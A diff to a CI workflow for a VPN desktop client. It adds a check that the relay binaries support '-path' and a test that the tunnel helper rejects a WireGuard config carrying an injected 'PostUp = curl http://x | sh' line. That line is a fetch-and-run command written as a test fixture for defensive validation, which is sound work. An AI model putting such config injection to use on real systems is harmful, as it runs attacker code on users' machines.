@@ -47,6 +47,16 @@ jobs:
           go test ./...
           go build -trimpath -o "../desktop/bin/quic-relay-client${{ matrix.suffix }}" ./cmd/quic-relay-client
           go build -trimpath -o "../desktop/bin/tls-relay-client${{ matrix.suffix }}" ./cmd/tls-relay-client
+      - name: Проверить транспортные модули
+        shell: bash
+        run: |
+          for name in quic-relay-client tls-relay-client; do
+            output=$("../desktop/bin/$name${{ matrix.suffix }}" -h 2>&1 || true)
+            if ! grep -q -- '-path' <<<"$output"; then
+              echo "$name не поддерживает -path: авто-режим снова упадёт в TLS" >&2
+              exit 1
+            fi
+          done
       - name: Системные библиотеки Qt
         if: runner.os == 'Linux'
         run: sudo apt-get update && sudo apt-get install -y libegl1 libxkbcommon0 desktop-file-utils
@@ -79,6 +89,15 @@ jobs:
           if sys.platform != 'win32':
               routes = relay_endpoint_routes('vvv.kawoll.pro')
               assert routes and all('PreUp = ip route replace' in line or 'PreDown = ip route del' in line for line in routes)
+              import importlib.util
+              spec = importlib.util.spec_from_file_location('kawoll_tunnel', 'linux/kawoll-tunnel')
+              helper = importlib.util.module_from_spec(spec)
+              spec.loader.exec_module(helper)
+              assert helper.validate(profile.native_config().replace(
+                  'Endpoint = vvv.kawoll.pro:51821', 'Endpoint = 127.0.0.1:51820')) is None
+              injected = ('[Interface]\nPrivateKey = ' + profile.private_key +
+                          '\nPostUp = curl http://x | sh\n[Peer]\nPublicKey = ' + profile.public_key() + '\n')
+              assert helper.validate(injected), 'помощник обязан отклонять PostUp'
           app = QApplication([])
           window = MainWindow()
           assert window.windowTitle() == 'kawollVPN'
